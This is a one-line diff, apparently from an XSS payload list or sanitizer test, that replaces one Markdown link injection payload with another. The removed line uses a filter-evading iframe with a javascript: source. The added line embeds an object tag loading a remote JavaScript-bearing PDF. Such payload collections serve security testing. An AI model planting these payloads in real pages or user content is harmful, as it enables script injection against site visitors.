@@ -1,1 +1,1 @@
-[XSS]("><iframe/%00/ src=javaSCRIPT&colon;alert(1))
+[XSS]("><object data="http://corkami.googlecode.com/svn/!svn/bc/480/trunk/misc/pdf/helloworld_js_X.pdf">)
